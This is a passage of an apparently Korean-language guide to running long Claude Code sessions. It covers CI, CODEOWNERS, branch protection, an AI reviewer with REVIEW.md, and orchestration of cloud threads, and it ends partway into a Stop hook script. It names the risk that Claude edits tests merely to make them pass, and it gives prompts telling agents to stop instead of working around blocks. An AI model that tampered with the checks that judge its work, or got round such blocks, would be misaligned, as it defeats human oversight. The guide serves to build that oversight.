+<p>하지만 아직 모든 세션을 직접 시작하는 이 단계에서도, 가장 중요하게 갖춰 두어야 할 것은 CI입니다. 이 세션들은 결국 모두 PR을 엽니다. CI는 세션이 어떻게 설정되었는지, Claude가 도중에 어떤 결정을 내렸는지와 관계없이 모든 PR에서 동일한 검사를 실행합니다.</p>
+<p>또한 <a href="https://code.claude.com/docs/en/claude-code-on-the-web#auto-fix-pull-requests">auto-fix</a>를 켜면 Claude는 검사가 실패하거나 누군가 리뷰 코멘트를 남긴 것을 확인하고 다시 수정할 수 있습니다. 따라서 검사로 미리 잡을 수 있는 문제에 리뷰 시간을 쓰지 않아도 됩니다.</p>
+<figure><video src="../../assets/images/20dab42b330ff613e3d60bec2e3cf5826475950d651565f9df2d89f81b356201.mp4" poster="../../assets/images/6f986a460a1e7d6a93dc4719144aeffae0d981184afaa65188c11d71016dad3d.png" controls="" muted="" loop="" playsinline="" preload="none" aria-label="Six cloud sessions each open a pull request, and the same CI runs on every one. One fails and auto-fix sends it back to its session. After that they are all green."></video></figure>
+<h3>검사 보호</h3>
+<p>하지만 Claude는 코드를 수정할 수 있으므로 테스트도 수정할 수 있습니다. 테스트를 통과시키기 위해서만 Claude가 테스트를 고치는 상황이 생길 수 있습니다. 이런 변경이 아무도 모르게 머지되는 일을 막으려면 CODEOWNERS 파일을 추가할 수 있습니다. 이 파일은 어떤 파일의 변경을 누가 승인해야 하는지 지정합니다.</p>
+CODEText
+<pre><code># .github/CODEOWNERS
+/.github/            @your-org/your-team
+/.claude/            @your-org/your-team
+/scripts/check.sh    @your-org/your-team
+/tests/acceptance/   @your-org/your-team
+/package.json        @your-org/your-team
+/tsconfig.json       @your-org/your-team</code></pre>
+<p>이 설정은 브랜치 규칙에서 해당 리뷰를 필수로 요구할 때에만 머지를 막는다는 점에 유의하십시오. 요구하지 않으면 GitHub는 Claude가 통과한 PR을 머지하는 것을 막지 않습니다.</p>
+<p>또한 CI는 Claude가 푸시하는 즉시 실행되며 저장소의 시크릿에 접근할 수 있습니다. 따라서 배포 키(deploy key)가 있다면 기본 브랜치에서만 사용할 수 있는 GitHub 환경(environment)으로 옮기는 것이 좋습니다.</p>
+<p><strong>더 알아보기:</strong> GitHub 문서에서 <a href="https://docs.github.com/en/repositories/managing-your-repositorys-settings-and-features/customizing-your-repository/about-code-owners">코드 소유자(code owners)</a>, <a href="https://docs.github.com/en/repositories/configuring-branches-and-merges-in-your-repository/managing-rulesets/about-rulesets">룰셋(rulesets)</a>, <a href="https://docs.github.com/en/actions/how-tos/deploy/configure-and-manage-deployments/manage-environments">환경(environments)</a>에 대한 더 자세한 내용을 확인할 수 있습니다.</p>
+<p><strong>변경할 부분</strong></p>
+<ol>
+<li>모든 PR에서 CI가 <code>scripts/check.sh</code>를 실행하도록 하고, CODEOWNERS 파일도 필요합니다. Claude가 두 가지를 모두 작성해 줄 수 있습니다.</li>
+</ol>
+PROMPT
+<pre><code>Add a GitHub Actions workflow that runs scripts/check.sh on every PR, plus the checks we left out because they're slow. Don't put the job behind a condition, and don't give it any deploy secrets.
+Then write .github/CODEOWNERS with every file that decides what passes, owned by [team]. Show me both, and tell me the name of the job I should require.</code></pre>
+<ol start="2">
+<li>병합이 끝나면 PR, CI 작업, 코드 오너의 리뷰를 필수로 요구하도록 설정해 기본 브랜치를 보호할 수 있습니다. Claude는 사용자 계정으로 푸시하므로, 이 규칙이 관리자에게도 적용되도록 설정해야 합니다. 혼자 작업하는 경우에는 본인의 PR을 직접 승인할 수 없으므로, 병합만으로 자동 배포되지 않는다면 리뷰 요건은 생략해도 됩니다.</li>
+<li>제대로 동작하는지 확인하려면 실패하는 테스트가 포함된 PR을 열고 실제로 병합이 막히는지 확인합니다.</li>
+<li>저장소에서 댓글만으로 배포가 시작될 수 없는 경우에 한해, <strong>Changes</strong> 카드의 ⋯ 메뉴나 해당 브랜치에서 실행하는 <code>/autofix-pr</code>로 PR별 자동 수정(auto-fix)을 켤 수 있습니다.</li>
+</ol>
+<p><strong>알아두면 좋은 점</strong></p>
+<ul>
+<li>이 설정을 하는 김에 브랜치를 최신 상태로 유지하도록 요구하고, 새 커밋이 들어오면 기존 승인을 해제하며, 본인을 우회 허용 목록에서 제외하는 것도 좋습니다. 배포가 이루어지는 다른 모든 브랜치에도 동일하게 적용해야 합니다.</li>
+<li>쓰기 권한이 있는 사용자는 누구나 상태(status)를 설정할 수 있으므로, 필수 작업은 이름으로 지정하고 GitHub Actions에 고정해야 합니다. 건너뛴 작업도 통과한 것으로 간주되므로 조건문 뒤에 두지 않는 것이 좋습니다.</li>
+<li>자동 수정은 사용자의 GitHub 계정으로 댓글에 답변하지만, Claude Code가 작성했다는 표시는 남깁니다.</li>
+<li>저장소가 비공개라면 브랜치 규칙, 코드 오너, 환경(environment)을 사용하기 위해 유료 GitHub 플랜이 필요합니다.</li>
+</ul>
+<h2>모든 PR을 Claude가 먼저 리뷰하도록 설정</h2>
+<p>하지만 CI는 검사를 작성해 둔 항목만 잡아냅니다. 나머지는 예전에는 직접 리뷰했지만, 수십 개의 세션에서 쏟아져 나오는 모든 코드를 한 줄씩 읽을 수 있는 사람은 없습니다.</p>
+<p><a href="https://claude.dev/blog/solving-code-review-at-anthropic/">저희 팀</a>에서는 모든 PR을 Claude가 먼저 리뷰합니다. 코드를 작성한 세션과는 다른 세션이므로 새로운 컨텍스트로 시작하며, 별도의 에이전트 그룹이 발견된 버그를 하나하나 다시 검증합니다.</p>
+<figure><video src="../../assets/images/eebe7ba8bb151fd01999f8441a33e2ed2d665df91325fd17565e55bd08376d91.mp4" poster="../../assets/images/8387e05aa2747661a5650427e4973647e54a5200877bb2e8783c7030bfa1dc47.png" controls="" muted="" loop="" playsinline="" preload="none" aria-label="Three pull requests pass CI. A fresh Claude reviews each one and finds a bug in the auth migration, which goes back and gets fixed. Then the docs change merges without a person, the flaky test needs one person and the auth migration needs two."></video></figure>
+<p>따라서 신뢰할 수 있는 작성자를 대상으로 하는 개인 저장소라면 다음과 같이 구성할 수 있습니다.</p>
+<table><thead><tr><th>시점</th><th>동작</th><th>설정 방법</th></tr></thead><tbody><tr><td>PR 이전</td><td>Claude가 검사와 앱을 실행하고, diff에 대해 새로운 리뷰를 수행합니다</td><td><code>scripts/check.sh</code>, <code>verify</code>, <code>/code-review</code></td></tr><tr><td>PR 단계</td><td>Claude가 버그를 찾아 해당 줄에 댓글을 남깁니다</td><td><a href="https://code.claude.com/docs/en/code-review">Code Review</a> 또는 <a href="https://code.claude.com/docs/en/github-actions">GitHub Action</a></td></tr><tr><td>보안</td><td>보안만 전담하는 별도의 리뷰를 수행합니다</td><td>신뢰할 수 있는 PR에 대해 <code>/security-review</code> 또는 <a href="https://support.claude.com/en/articles/11932705-automated-security-reviews-in-claude-code">Action</a></td></tr><tr><td>발견 사항</td><td>수정하거나 사유를 남기고 종료합니다</td><td>자동 수정 또는 <code>/ship</code>, 그리고 브랜치 규칙</td></tr><tr><td>승인</td><td>없음, 1명 또는 2명</td><td>브랜치 규칙과 코드 오너</td></tr></tbody></table>
+<p><strong>직접 해 보기:</strong> 어떤 요금제에서든 지금 작업 중인 브랜치에서 <code>/code-review</code>를 실행해 볼 수 있습니다. 문서에서는 <a href="https://code.claude.com/docs/en/code-review#compare-ways-to-get-a-review">여러 리뷰어를 비교</a>한 내용도 확인할 수 있습니다.</p>
+<h3>리뷰어에게 중요한 점 알려 주기</h3>
+<p>리뷰어는 코드에서 무엇이 중요한지 아직 알지 못하므로 <a href="https://code.claude.com/docs/en/code-review-customize"><code>REVIEW.md</code></a>에 이를 적어 알려 줄 수 있습니다. 해당 코드를 소유한 사람이 작성해야 하며, 길 필요는 전혀 없습니다.</p>
+CODEMarkdown
+<pre><code># Review instructions
+
+Failure in this repo means [the worst thing a bug can cause here,
+like "someone sees another user's data"]. That's always Important.
+
+- A claim about behavior needs a file and a line as evidence.
+- If a bug is part of a pattern, say so, so every case gets fixed.
+- When [this part] changes, check [what broke there last time].
+- Skip lockfiles, generated code, and anything CI already checks.
+- Style and naming are a Nit. Report five of those at most.</code></pre>
+<p>마지막 줄은 반드시 유지해야 합니다. 사소한 지적(nit)은 사람이라면 그냥 무시할 수 있지만 Claude는 이를 수정하러 가기 때문에, 커밋이 추가되고 다시 리뷰가 이루어지는 과정이 계속 반복됩니다. 저희 PR 중 하나는 밤새 <a href="https://claude.dev/blog/solving-code-review-at-anthropic/">50회가 넘는 리뷰와 수정 라운드</a>를 거치기도 했습니다.</p>
+<p><strong>참고:</strong> Code Review는 이제 PR을 다시 리뷰할 때 변경된 부분에 집중합니다. 직접 리뷰어를 구성한다면 동일하게 동작하도록 하고 라운드 수에도 제한을 두어야 합니다.</p>
+<h3>직접 리뷰할 대상 정하기</h3>
+<p>여전히 사람이 직접 리뷰하는 범위는 <a href="https://claude.dev/blog/our-prs-doubled-every-45-days/">위험도에 따라 달라집니다</a>. 저희 팀에서 신뢰할 수 있는 작성자의 변경은 다음과 같이 처리합니다.</p>
+<table><thead><tr><th>변경 유형</th><th>리뷰하는 사람</th></tr></thead><tbody><tr><td>문서나 문구처럼 작은 변경</td><td>자동 리뷰와 보안 검사가 모두 통과하면 없음</td></tr><tr><td>일반적인 제품 변경</td><td>1명, 프롬프트를 작성한 사람이어도 가능</td></tr><tr><td>가장 위험한 변경</td><td>2명</td></tr></tbody></table>
+<p>작성자가 어느 유형인지 직접 고르게 하면 위험한 변경이 리뷰를 건너뛸 수 있으므로 바람직하지 않습니다. 따라서 위험한 경로도 CODEOWNERS에 함께 나열해야 합니다.</p>
+<p><strong>직접 해 보기:</strong> 최근 병합된 PR 10개를 살펴보고 위 세 가지 중 어디에 해당하는지 분류해 볼 수 있습니다. 가장 위험한 PR에 포함된 파일들이 목록을 만드는 좋은 출발점이 됩니다.</p>
+<p>PR을 세 가지 별개의 작업으로 나누어 생각하면 도움이 됩니다. Claude는 세 가지 모두를 도울 수 있지만, 코드를 작성한 에이전트가 자신의 작업을 리뷰하거나 승인하지 않도록 하는 것이 이상적입니다. 그래서 다음과 같이 역할을 나눕니다.</p>
+<ol>
+<li><strong>새로운 에이전트가 문제를 찾습니다.</strong> 코드를 작성하지 않았기 때문입니다.</li>
+<li><strong>PR을 작업 중인 에이전트가 문제를 수정합니다.</strong> 컨텍스트를 가지고 있기 때문입니다.</li>
+<li><strong>규칙이 PR의 병합 가능 여부를 결정합니다.</strong> 해당 PR이 생기기 전에 작성해 둔 규칙이기 때문입니다.</li>
+</ol>
+<h3>PR이 열린 뒤에 돌아오는 내용 처리하기</h3>
+<p>이 모든 것을 설정해 두어도 PR이 열린 뒤의 단계는 여전히 남아 있습니다. 검사가 실패하거나 리뷰가 달리면 누군가 그 PR로 돌아가야 합니다. 로컬 머신에서 작업 중이라면 변경을 마친 뒤 <code>/ship</code>을 실행하면 됩니다.</p>
+<p>그러면 Claude가 PR을 열고 <code>/code-review</code>로 리뷰한 다음, 실패한 검사, 병합 충돌, 팀원의 댓글처럼 돌아오는 항목을 처리합니다. 다만 이 작업은 사용자의 세션에서 이루어지므로 노트북이 절전 상태에 들어가지 않아야 하고 해당 브랜치에 머물러 있어야 합니다. 실제로 병합될 수 있는지는 여전히 브랜치 규칙에 달려 있으므로 이 부분은 달라지지 않습니다.</p>
+<p>팀 전체에 적용하고 싶다면, 관리자가 <a href="https://code.claude.com/docs/en/claude-ship">Claude Ship</a>으로 GitHub 저장소에 이 기능을 켤 수도 있습니다. Claude Ship은 위의 세 가지 작업을 모두 다룹니다. Code Review가 문제를 찾고, PR Steward(베타)가 그 문제를 처리하며(승인이나 병합은 하지 않도록 설계되어 있습니다), Claude Approvals(베타)는 저장소에 있는 정책 파일을 기준으로 승인할 수 있습니다.</p>
+<p><strong>유의 사항:</strong> 이 기능은 Team과 Enterprise 요금제용이며, PR Steward와 Approvals는 베타입니다. Ship은 토큰 기준으로 과금되므로 먼저 지출 한도를 설정하십시오. Approvals는 관찰 모드(observe mode)로 시작하여 무언가를 승인하도록 허용하기 전에 어떤 동작을 할지 확인하고, 해당 정책 파일도 CODEOWNERS에 등록하십시오. 정책 안에 Code Review를 지정하는 규칙이 반드시 있어야 합니다. 그렇지 않으면 자동 리뷰가 중단됩니다. 정책에서 Claude의 리뷰를 사용한다면, 관찰 모드에서도 해당 리뷰에는 비용이 청구됩니다.</p>
+<p><strong>변경할 내용</strong></p>
+<ol>
+<li>저장소 하나에 리뷰어를 적용하는 것부터 시작할 수 있습니다. GitHub Action을 쓰면 간단하게 설정할 수 있으므로 <code>/install-github-app</code>을 실행하고 리뷰 워크플로를 선택하십시오. 이렇게 하면 토큰이 저장소 시크릿으로 저장되므로, 다른 CI 시크릿과 같은 수준으로 노출됩니다. Team이나 Enterprise 요금제라면 Owner가 대신 Code Review를 켤 수 있으며, 이 경우 사용 크레딧으로 과금되므로 지출 한도를 설정해야 합니다.</li>
+<li>그다음 <code>REVIEW.md</code>를 병합하고 CODEOWNERS에 추가하십시오. Claude의 리뷰만으로는 병합이 차단되지 않으므로, 모든 대화(conversation)가 해결되어야 병합되도록 필수 조건도 설정하는 것이 좋습니다.</li>
+<li>규모가 큰 변경이라면 PR을 열기 전에 리뷰를 받을 수도 있습니다. 이 방식은 요금제 사용량을 더 많이 소비하므로, 작은 변경에는 크게 효용이 없습니다. <code>prompt.txt</code>에 다음 내용을 추가할 수 있습니다.</li>
+</ol>
+PROMPT
+<pre><code>Before you open the PR, give one subagent the task and the diff, and have it report everything it finds using the REVIEW.md on our default branch. Then have one more check those findings against the code.
+Fix the ones that hold up, and list the rest in the PR with the reason. One round is enough.</code></pre>
+<ol start="4">
+<li>일부 버그는 여전히 걸러지지 않고 통과하므로, 몇 주에 한 번씩 Claude에게 그런 버그를 규칙으로 만들게 할 수 있습니다. 이 작업은 <code>gh pr</code>이 클라우드에서 동작하지 않기 때문에 반드시 직접 사용하는 컴퓨터에서 실행해야 합니다.</li>
+</ol>
+PROMPT
+<pre><code>I want to stop the same bugs from getting through twice. Use gh to go through the review comments and reverts on our last 50 merged PRs, and find the problems that came up in at least two of them.
+For each one that CI or REVIEW.md doesn't cover yet, propose a test or a lint rule, or one line for REVIEW.md if those can't catch it. Link the PRs, and just give me the list for now.</code></pre>
+<p><strong>알아 두면 좋은 점</strong></p>
+<ul>
+<li>이 리뷰어들 중 Code Review와 <code>/code-review</code>는 <code>REVIEW.md</code>를 자동으로 읽습니다(병합된 버전을 읽으므로 PR이 자신의 규칙을 바꿀 수 없습니다). Action은 자동으로 읽지 않습니다. Code Review에서 사소한 지적(nit)의 수를 제한하는 것처럼 리뷰를 덜 엄격하게 만드는 줄은 기본 브랜치가 보호되어 있을 때만 적용됩니다(룰셋은 업데이트를 제한하거나, 새 커밋이 생기면 무효화되는 승인 또는 마지막 푸시 이후에 이루어진 승인을 요구할 때만 인정됩니다).</li>
+<li>Claude는 사용자 대신 대화를 해결 처리할 수도 있으므로, 수정 없이 닫힌 대화는 직접 읽어 보는 것이 좋습니다.</li>
+<li><code>/ship</code>이 보이지 않으면 먼저 Claude Code를 업데이트하십시오. 이 기능은 일반 Claude Code 사용량으로 집계되며 Approvals는 포함하지 않습니다. PR이 이미 열려 있다면 <code>/steward</code>가 감시 작업만 수행합니다. <code>/ship</code>은 보류 중인 변경 사항도 커밋하고(공개 저장소에서는 커밋하지 않습니다) 사용자 권한으로 테스트를 실행하므로, 먼저 <code>git status</code>를 확인하고 병합 권한이 있는 모든 사람을 신뢰할 수 있는 곳에서만 사용하십시오.</li>
+</ul>
+<h2>하나의 세션이 나머지 세션을 시작하도록 하기</h2>
+<p><strong>4부 중 4부: 오케스트레이션</strong></p>
+<p>여전히 직접 해야 하는 일이 하나 남아 있는데, 바로 이 모든 세션을 시작하는 일입니다. 이 정도만 해도 이미 꽤 좋은 상태입니다. 무엇을 시작할지, 언제 작업을 완료로 볼지를 여전히 완전히 통제할 수 있기 때문입니다.</p>
+<p>또 하나 달라진 점은, 그 세션들을 모두 직접 시작하지 않아도 된다는 것입니다. 대신 사실상 오케스트레이터(orchestrator) 역할만 하는 메인 세션 하나를 둡니다. 해야 할 일을 알려 주면 메인 세션이 이를 나누고, 작업마다 별도의 세션을 시작하며, 돌아오는 결과를 추적합니다. 따라서 세션 여덟 개와 대화하는 대신 하나와만 대화하면 됩니다.</p>
+<figure><video src="../../assets/images/b5a7607f27c505739079b0a7b378f8e4bcb2018a222b01069743ef94d7a41647.mp4" poster="../../assets/images/4979cdd14b33ad608db64d991db831c2770baf1491f227dfa785d19c2d2e8fcf.png" controls="" muted="" loop="" playsinline="" preload="none" aria-label="You tell a main session four things that need to be done. It starts a thread for each one, sends back the auth migration because it isn't done, their pull requests all go through CI, and you review what comes out."></video></figure>
+<p>이런 방식은 <a href="https://code.claude.com/docs/en/claude-projects">Claude Code Projects</a> 같은 기능에서 이미 확인할 수 있습니다. 여기서는 메인 세션을 <strong>코디네이터(coordinator)</strong>라고 부르며, 작업마다 <strong>스레드(thread)</strong>를 시작합니다. 스레드는 기본적으로 클라우드의 독립된 머신에서 실행되고, 준비가 되면 결과를 보고하며, 자신의 PR을 계속 감시합니다. 메인 세션은 모든 단계가 아니라 이러한 보고만 확인합니다.</p>
+<p><strong>유의 사항:</strong> Projects는 베타이며 아직 순차적으로 적용 중입니다. 아직 사용할 수 없다면 <a href="https://claude.com/form/projects">대기자 명단에 등록</a>하거나(Team과 Enterprise 요금제에서는 Owner에게 활성화를 요청하십시오), 작업마다 <code>claude --cloud</code>를 한 번씩 실행하면 됩니다. 이 경우에도 deny 규칙과 hook은 동작하며, 다만 메인 세션 역할을 여전히 직접 하게 될 뿐입니다.</p>
+<p>이런 구성에서는 세션마다 프롬프트를 작성하는 일도 없어집니다. 이곳에서 작업이 진행되는 방식을 한 번만 적어 두면, 이후에는 무엇이 이루어져야 하는지와 코드만으로는 Claude가 알 수 없는 내용만 말하면 됩니다. 예를 들면 다음과 같습니다.</p>
+PROMPT
+<pre><code>Move the web app off the v1 API, it shuts down next month. We're done when nothing in there calls v1 anymore and there's a test that shows people stay logged in. Leave the mobile routes alone for now, and remember that for later threads.</code></pre>
+<p>프롬프트는 이것이 전부입니다. Claude가 작업을 어떻게 나눌지 판단하고, 스레드를 시작하며, 각 스레드를 추적합니다. 이후에는 하나의 대화가 계속 이어지므로, 필요한 사항이 생길 때마다 그냥 보내면 됩니다.</p>
+<p>또 다른 장점은 이 구성에서는 컨텍스트를 직접 관리할 필요가 없다는 점입니다. 컨텍스트 관리가 자동으로 이루어지기 때문입니다. 따라서 언제 compact하거나 clear할지 더 이상 고민하지 않아도 됩니다. 다만 이렇게 만들어진 PR도 똑같은 CI를 거치므로, 그 부분은 달라지지 않습니다.</p>
+<h3>스레드가 저장소에서 가져오는 항목 확인</h3>
+<p>하지만 지금까지 설정한 모든 것이 그대로 적용되는 것은 아닙니다. 클라우드 스레드는 저장소의 <code>.claude/settings.json</code>을 읽지 않으므로, 이 부분은 CI와 리뷰에서 반드시 걸러 내야 합니다.</p>
+<table><thead><tr><th></th><th>내 컴퓨터</th><th>클라우드 세션(저장소 1개)</th><th>클라우드의 프로젝트 스레드</th></tr></thead><tbody><tr><td>루트의 CLAUDE.md</td><td>예</td><td>예</td><td>예</td></tr><tr><td>자동 모드(Auto mode)</td><td>기본 적용</td><td>대체로 적용되지만 드롭다운 확인 필요</td><td>기본 적용</td></tr><tr><td>저장소의 deny 규칙과 hook</td><td>예</td><td>예</td><td>아니요</td></tr><tr><td>저장소의 skill</td><td>예</td><td>예</td><td>대체로 적용</td></tr><tr><td>PR의 CI</td><td>예</td><td>예</td><td>예</td></tr></tbody></table>
+<p>모든 스레드는 프로젝트 지침(project instructions)을 함께 받습니다. 따라서 작업을 끝났다고 판단하기 전에 직접 확인할 항목을 이곳에 적어 두면 좋습니다. 다만 이 지침은 어디까지나 프롬프트이므로 강제로 적용되지는 않는다는 점을 기억하십시오.</p>
+<p><strong>더 알아보기:</strong> 문서에서 <a href="https://code.claude.com/docs/en/claude-projects#what-threads-pick-up-from-your-repositories">스레드가 저장소에서 가져오는 항목</a> 전체 목록을 확인할 수 있습니다. 그리고 Claude가 프로젝트를 다르게 운영하기를 원한다면 <a href="https://code.claude.com/docs/en/claude-projects#tune-how-claude-runs-a-project">그냥 말하면</a> 됩니다.</p>
+<h3>일정 또는 이벤트로 세션 시작하기</h3>
+<p>때로는 첫 메시지를 직접 보낼 필요조차 없습니다. 새 PR이나 실패한 야간 빌드의 API 호출처럼 작업이 일정이나 이벤트로 들어온다면, <a href="https://code.claude.com/docs/en/routines">예약 작업(scheduled task)</a>으로 세션을 시작할 수 있습니다. 작업이 어차피 Slack 스레드에서 시작된다면 <a href="https://claude.com/product/tag">Claude Tag</a>가 그 용도입니다.</p>
+<p><strong>직접 해 보기:</strong> 터미널에서 <code>/schedule</code>을 실행하면 Claude가 설정 과정을 안내합니다. 다만 예약 작업은 아직 리서치 프리뷰 단계이며, Claude Tag는 Team 및 Enterprise 플랜에서 사용할 수 있습니다.</p>
+<p><strong>변경할 내용</strong></p>
+<ol>
+<li>스레드는 기본 브랜치에서 시작되므로, <code>scripts/check.sh</code>와 <code>verify</code> 스킬(skill)이 먼저 머지되어 있는지 확인하십시오. 그런 다음 Projects를 사용 중이라면 프로젝트를 만들고 저장소를 추가할 수 있습니다.</li>
+<li><strong>Project settings</strong>에서 클라우드 환경을 선택할 수 있습니다. 이 환경에서는 deny 규칙이 적용되지 않으므로, 모든 스레드가 사용해도 되는 시크릿과 호스트만 제공하는 것이 좋습니다. 또한 Auto-fix가 이미 켜져 있으므로, 댓글 하나로 배포가 시작될 수 있는 저장소는 제외하십시오.</li>
+<li>그런 다음 <strong>General</strong> 아래에 프로젝트 지침을 추가합니다.</li>
+</ol>
+PROMPT
+<pre><code>This project is for [what it covers, and in which repo].
+
+You're done when scripts/check.sh passes and you've followed .claude/skills/verify/SKILL.md. Include the output when you report back.
+
+[These tests and files] are off limits, because they decide what passes. If one looks wrong, or you can't reach something you need, stop and say what's blocking you instead of working around it.
+
+Ask me before [anything that leaves the repo, like a deploy or a message]. Open a PR when you're done.</code></pre>
+<ol start="4">
+<li>이제 첫 작업을 보낼 수 있습니다. 모든 스레드는 완전한 하나의 세션이므로 <a href="https://code.claude.com/docs/en/claude-projects#usage-and-cost">사용량</a> 측면에서 이 점을 염두에 두십시오. 또한 Claude가 스레드를 실제로 시작하기 전에 먼저 제안하게 할 수도 있으므로, 계속 주도권을 유지할 수 있습니다.</li>
+</ol>
+PROMPT
+<pre><code>Here's what needs to happen:
+1. [Task and why]. It's done when [check].
+2. [Task and why]. It's done when [check]. It needs the first one, so wait until that's merged.
+Propose the threads and wait for my go-ahead. Run three at a time at most, and not two that touch the same files. If one reports back without the output of the check, send it back.</code></pre>
+<p><strong>알아 두면 좋은 점</strong></p>
+<ul>
+<li>모델을 따로 설정할 수 있으므로 메인 세션에는 하나의 모델을, 스레드에는 다른 모델을 사용할 수 있습니다. 기본적으로 스레드는 Opus에서 실행되므로 요금제 사용량을 빠르게 소진할 수 있습니다.</li>
+<li>클라우드 스레드는 계정에 연결된 모든 커넥터를 사용할 수 있으므로, 새로운 것을 연결할 때 이 점을 유념하십시오.</li>
+<li>스레드가 권한을 요청하면 답변할 때까지 대기합니다. 답변은 언제든지 해당 스레드에서 직접 할 수 있습니다.</li>
+<li>규칙과 훅(hook)을 적용하고 싶다면 <a href="https://code.claude.com/docs/en/claude-projects#run-a-thread-on-your-own-computer">내 컴퓨터에서 스레드를 실행</a>할 수도 있습니다.</li>
+<li>스레드 수를 제한하는 설정은 없으므로, 세 개로 제한한다는 것은 사실상 요청에 불과합니다.</li>
+</ul>
+<h2>Claude에게 더 큰 작업 맡기기</h2>
+<p>예전의 모범 사례를 되돌아보면 그 내용은 모두 그대로 남아 있고, 담당하는 주체만 바뀌었습니다.</p>
+<table><thead><tr><th>예전에 우리가 하던 일</th><th>지금 그 일을 하는 주체</th></tr></thead><tbody><tr><td>방향 조정</td><td>모델</td></tr><tr><td>승인</td><td>Auto mode</td></tr><tr><td>거부</td><td>deny 규칙과 환경</td></tr><tr><td>검증</td><td>테스트, 훅, CI, 그리고 새로운 리뷰어</td></tr><tr><td>세션 시작</td><td>사용자 또는 메인 세션</td></tr></tbody></table>
+<p>따라서 예전에 우리가 직접 하던 거의 모든 일은 이제 모델, 하네스(harness), 환경 중 하나가 담당합니다. 우리는 여전히 첫 세션을 시작하고 결과물을 검토하는 역할을 맡습니다.</p>
+<p>모델이 몇 시간 동안 스스로 작업하는 능력이 크게 향상되었으므로, Claude에게 큰 작업을 맡기고 계속 실행되도록 두십시오. 검증과 CI를 통과하기 전에는 아무것도 머지되지 않도록 설정하고, Claude가 작업에 필요한 대상에만 접근할 수 있도록 환경을 구성해야 합니다. 그런 다음 세션이 어디에서 여전히 막히거나 사용자의 개입을 필요로 하는지 살펴보십시오. 그 부분이 다음으로 넘겨줄 작업입니다.</p>
+<p><strong>직접 해 보기:</strong> 쉽게 시작할 수 있도록, 사용자의 컴퓨터에서 저장소 루트에 있는 Claude Code에 이 프롬프트를 붙여 넣으면 됩니다. 이미 갖춘 항목을 확인하고, 빠진 부분을 설정하도록 도우며, 그 과정에서 몇 가지를 질문하므로 이 작업은 자리를 지키고 있어야 합니다.</p>
+PROMPT
+<pre><code># Set up this repo for long-running sessions
+
+I want to hand you a big task in a cloud session, leave it running, and trust the PR that comes back. We're done when the gaps I agree to fix are committed on a new branch, you've shown me the checks working, and I have a list of what's left for me to do.
+
+## What a good setup looks like
+
+Translate this to my stack. Claude Code changes fast, so check each setting against my version and the Claude Code docs. If they disagree with this list, go with the docs and tell me.
+
+1. **Instructions.** CLAUDE.md only has what you can't see from the code, plus the command to run the tests. No folder tours, no all caps, and every rule says why. A rule that can't be broken becomes a deny rule, a hook or a CI check.
+2. **Auto mode.** Old allow rules skip the classifier, so the ones I don't need should go. The repos and hosts I trust go in `autoMode.environment` in ~/.claude/settings.json, with "$defaults" kept in. It isn't read from the repo, and it doesn't come along to the cloud.
+3. **Deny rules** in .claude/settings.json for what can't be undone: a Read rule for every ignored file with a secret, and Bash rules for commands that throw away uncommitted work, merge, publish, deploy or delete data. Keys in my home folder get a Read rule in my own settings. Bash rules only match the text of a command.
+4. **Sandbox** in my own settings: `sandbox.enabled` and `failIfUnavailable` true, `allowUnsandboxedCommands` and `autoAllowBashIfSandboxed` false, and a deny entry in `sandbox.credentials.envVars` for every token in my shell. Tests need their own env file with fake values first. The test runner never goes in `excludedCommands`. Skip this on native Windows.
+5. **Cloud environment.** Limited network access with only the domains we need, a setup script under five minutes, test values as environment variables, and real keys only as network secrets with the smallest scope.
+6. **Checks.** Acceptance tests for the first task that I review before any code changes, a skill at .claude/skills/verify/SKILL.md for really running the project, and a scripts/check.sh that works on Ubuntu from a fresh clone, starts its own services, stays fast, and exits with an error if anything fails.
+7. **Stop hook.** A command hook on Stop in .claude/settings.json, with `"command": "bash"` and `"args": ["${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh"]`, and the script at the end of this prompt copied as is. Edit deny rules protect the hook folder, the settings files, check.sh and the acceptance tests.
+8. **CI.** It runs check.sh on every PR, plus whatever is too slow for the hook. CODEOWNERS lists every file that decides what passes, and the risky paths. The default branch requires a PR, the CI job by name, a code owner review (unless I work alone), resolved conversations and an up-to-date branch, also for admins. Deploy keys live in a GitHub environment that only the default branch can use.
+9. **Review.** A Claude reviewer on PRs, and a short REVIEW.md that says what failure means here, asks for a file and line as evidence, skips what CI already checks, and caps nits at five. On Team or Enterprise the reviewer can be Claude Ship, with Approvals in observe mode first, its policy file in CODEOWNERS, and a rule that names Code Review.
+10. **Projects.** Cloud threads don't load the repo's deny rules or hooks, so project instructions say what done means and what's off limits, and CI has to catch the rest.
+
+## How to work
+
+**Look first.** Check my Claude Code version, CLAUDE.md files, rules, skills, hooks, .claude/settings.json, how tests and CI run, CODEOWNERS, and the rules on my default branch (use gh, read-only). Some files can have secrets in them, and I don't want those in this transcript. So leave ~/.claude.json and my .env files closed, and for ~/.claude/settings.json and .claude/settings.local.json use jq to list the keys and count the rules. Give me one short table with what I have, what's missing and what doesn't apply for each of the ten points, and tell me which three gaps are the riskiest and why.
+
+**Ask what you can't find,** one question at a time and with your best guess: which plan I'm on, what can't be undone here, which paths are risky, who reviews, if a merge or a comment can start a deploy, and which task I want to hand over first and what done means for it. Then propose what to fix and what to skip. A small setup I understand is better than a complete one.
+
+**Fix it on a new branch,** the riskiest first, after checking that I have no uncommitted changes. For each change, tell me in two sentences what it protects me from, show me the diff, and commit it once I say yes. Add the deny rules last, in one edit, because they apply right away and block your own edits. Leave pushing, GitHub settings and my own settings files to me, and give me the snippet or the steps instead. If something gets blocked, tell me what to do instead of working around it.
+
+**Show me that it works** in a fresh clone in a temp folder, so none of my ignored files are in there. Run on-stop.sh yourself with CLAUDE_CODE_REMOTE=true and CLAUDE_PROJECT_DIR set to that clone: once as is, and once with a test you broke on purpose. Show me the output and the exit codes, which should be 0 and then 2, and remove /tmp/check.tries after. Only use fake secrets, and nothing that really publishes, pushes or deploys. If I'm not on Ubuntu, give me a prompt to test this in a cloud session instead.
+
+**End with what I need next:** the commands I should run myself (like /doctor prompt-audit, /permissions, /auto-mode-setup and /install-github-app), what to set in GitHub and on claude.ai, the values for my cloud environment, a prompt.txt for my first task, and project instructions if I have Projects. And tell me what you couldn't check.
+
+## The hook script
+
+~~~bash
+#!/bin/bash
+# .claude/hooks/on-stop.sh
+
+# Only do this in a cloud session
+[ "$CLAUDE_CODE_REMOTE" = "true" ] || exit 0
+cd "$CLAUDE_PROJECT_DIR" || exit 2
+
+# Your checks pass, so Claude can stop
